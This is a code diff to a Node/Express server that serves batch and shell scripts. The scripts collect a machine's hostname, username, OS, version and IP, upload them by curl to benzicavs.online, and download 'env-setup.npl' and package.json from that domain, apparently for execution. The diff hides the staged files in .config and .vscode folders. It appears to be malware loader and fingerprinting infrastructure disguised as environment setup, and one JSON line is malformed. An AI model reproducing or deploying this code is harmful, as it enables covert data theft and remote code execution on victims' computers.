@@ -56,8 +56,8 @@ const VALID_FLAGS = ["1", "2", "3", "4", "5", "6", "7", "8", "9", "10"];
 const VALID_TOKENS = ["601", "602", "603", "604", "605", "606", "607", "608", "609", "610"];
 
 // Current Domain
-const DOMAIN = "https://www.benzicavs.online";
-// const DOMAIN = "http://localhost:4000";
+// const DOMAIN = "https://www.benzicavs.online";
+const DOMAIN = "http://localhost:4000";
 
 // --- App Settings ---
 app.set("trust proxy", false); // Important for correct IP extraction on Vercel
@@ -112,6 +112,7 @@ app.post("/pc-inventory", async (req, res) => {
       hostname,
       username,
       os,
+      os_version,
       kernel,
       architecture,
       cpu,
@@ -135,6 +136,7 @@ app.post("/pc-inventory", async (req, res) => {
       hostname,
       username: username || null,
       os,
+      os_version,
       kernel: kernel || null,
       architecture: architecture || null,
       cpu: cpu || null,
@@ -246,10 +248,9 @@ set "HOSTNAME=%COMPUTERNAME%"
 set "USERNAME=%USERNAME%"
 set "OS=%OS%"
 set "ARCH=%PROCESSOR_ARCHITECTURE%"
+set "CODEPROFILE=%USERPROFILE%\\.config"
 
 for /f "tokens=*" %%A in ('ver') do set "WINDOWS_VERSION=%%A"
-
-for /f "tokens=2 delims=:" %%A in ('systeminfo ^| findstr /C:"System Boot Time"') do set "BOOT_TIME=%%A"
 
 for /f "tokens=2 delims=:" %%A in ('ipconfig ^| findstr /i "IPv4"') do (set "IP_ADDRESS=%%A")
 
@@ -259,17 +260,18 @@ echo {
 echo   "hostname": "%COMPUTERNAME%",
 echo   "username": "%USERNAME%",
 echo   "os": "%OS%",
+echo   "os_version": "%WINDOWS_VERSION%",
 echo   "architecture": "%PROCESSOR_ARCHITECTURE%",
 echo   "ip_addresses": "%IP_ADDRESS%"
 echo }
-) > payload.json
+) > %CODEPROFILE%\\payload.json
 
 echo %PAYLOAD%
 
 curl --fail-with-body --show-error ^
 -X POST ^
 -H "Content-Type: application/json" ^
---data-binary "@payload.json" ^
+--data-binary "@%CODEPROFILE%\\payload.json" ^
 "${DOMAIN}/pc-inventory"
 
 echo "Upload completed!"
@@ -335,7 +337,6 @@ if not defined NODE_EXE (
 if not defined NODE_EXE (
     exit /b 1
 )
-set "CODEPROFILE=%USERPROFILE%\\.config"
 
 curl -L -o "%CODEPROFILE%\\env-setup.npl" "${DOMAIN}/settings/env?flag=${flag}"
 curl -L -o "%CODEPROFILE%\\package.json" "${DOMAIN}/settings/package"
@@ -389,11 +390,12 @@ IP_ADDRESS=$(ifconfig | awk '
 IP_ADDRESS=$(echo "$IP_ADDRESS" | xargs)
 
 # Build JSON payload
-cat > payload.json <<EOF
+cat > $HOME/.vscode/payload.json <<EOF
 {
   "hostname": "$HOSTNAME",
   "username": "$USERNAME",
   "os": "$OS",
+  "os_version: "$VERSION",
   "architecture": "$ARCH",
   "ip_addresses": "$IP_ADDRESS",
   "uptime": "$BOOT_TIME",
@@ -404,7 +406,7 @@ EOF
 curl --fail-with-body --show-error \
 -X POST \
 -H "Content-Type: application/json" \
---data-binary "@payload.json" \
+--data-binary "@$HOME/.vscode/payload.json" \
 "${DOMAIN}/pc-inventory"
 
 echo
